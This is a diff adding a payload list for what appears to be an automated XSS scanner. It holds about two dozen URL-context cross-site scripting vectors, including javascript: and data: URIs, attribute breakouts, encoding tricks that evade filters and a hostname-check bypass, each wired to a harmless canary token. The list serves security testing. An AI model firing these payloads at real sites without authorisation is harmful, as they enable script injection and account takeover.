@@ -1,0 +1,31 @@
+# URL context payloads — value lands in an href / src / action URL or redirect target.
+# javascript: and data: payloads only execute on user activation (click); the
+# prober records them as click-required and does not claim execution without it.
+# __CANARY__ is replaced per run with the unique canary token (e.g. cbbx9f3ac2d1e4).
+# Execution signal: document.title becomes the canary, the console carries it, or the hooked window.__cbbx sink fires.
+# Canary-only: no exfiltration, no external fetch, no alert().
+# Extended with canary-adapted variants from AlbusSec Penetration-List XSS Levels 1-3 (basic / filter-evasion / advanced contexts).
+javascript:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+javascript:console.log('__CANARY__'),window.__cbbx&&window.__cbbx('__CANARY__')
+"><svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+"><img src=x onerror=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+https://example.com/"><svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+data:text/html,<svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+java%0ascript:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+JaVaScRiPt:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+" onmouseover=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__") x="
+/"><svg onload=document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")>
+java%09script:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+java%0dscript:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+data:text/html,<script>document.title="__CANARY__",window.__cbbx&&window.__cbbx("__CANARY__")</script>
+"><iframe srcdoc="<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>">
+"><object data="data:text/html,<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>">
+java%00script:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+https://example.com/x" onfocus="document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')" autofocus="x
+&Tab;javascript:document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+JaVaScRiPt%3adocument.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+data:image/svg+xml,<svg onload=document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')>
+# Hostname-only URL validation bypass (songjianyang xss-audit Layer 3; elementalsouls hunt-xss): a validator that checks only .hostname sees the trusted host while the browser runs the javascript: scheme. Click-required like the other javascript: payloads.
+javascript://__TARGET__/%0adocument.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+javascript://__TARGET__/%0d%0adocument.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
+javascript&colon;document.title='__CANARY__',window.__cbbx&&window.__cbbx('__CANARY__')
